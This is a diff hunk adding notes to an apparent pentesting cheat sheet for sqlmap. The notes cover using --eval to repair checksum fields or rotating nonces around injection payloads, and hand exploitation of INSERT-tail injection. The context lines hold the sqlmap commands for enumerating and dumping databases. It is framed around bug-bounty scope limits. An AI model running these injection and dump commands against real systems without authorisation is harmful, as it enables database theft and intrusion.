@@ -1183,6 +1183,18 @@ sqlmap -r request.txt --batch
 
 # Enumerate
 # 🟡 sqlmap default UA is on every WAF — and a `--dump` of any non-trivial table fires hundreds of UNION/blind requests = textbook IDS sigs. PER OFFSEC RULES: in BB/disclosure, ONE row proves the bug — use `--dump --first 1 --last 1` or `--count`, never `--dump-all` (mass-extraction = out-of-scope per program policies).
+# Injection point wrapped in a length/checksum field, a CSRF nonce, or any value the
+# app recomputes: --eval runs Python before each request so sqlmap can repair the
+# envelope around its own payload. Needs SQLMAP_UNSAFE_EVAL=1 (sqlmap >= 1.9).
+#   SQLMAP_UNSAFE_EVAL=1 sqlmap -u <url> --data '{"raw":"<prefix>*"}' \
+#     --eval "i=raw.find('>'); raw=(raw[:i-2]+('%02X'%len(raw[i:]))+raw[i:]) if i>1 else raw"
+# Guard the expression: parameter-replace payloads drop your markers and a bare
+# .index() raises, killing the run. Same trick re-fetches a rotating _wpnonce.
+
+# Context matters: error-based and UNION payloads assume a SELECT/WHERE. Injection into
+# the tail of an INSERT ... VALUES often tests as "not injectable" while being trivially
+# exploitable by hand with stacked queries or ||. Confirm manually before believing sqlmap.
+
 sqlmap -r request.txt --dbs                  # databases
 sqlmap -r request.txt -D <DB> --tables       # tables
 sqlmap -r request.txt -D <DB> -T <TABLE> --dump  # dump table
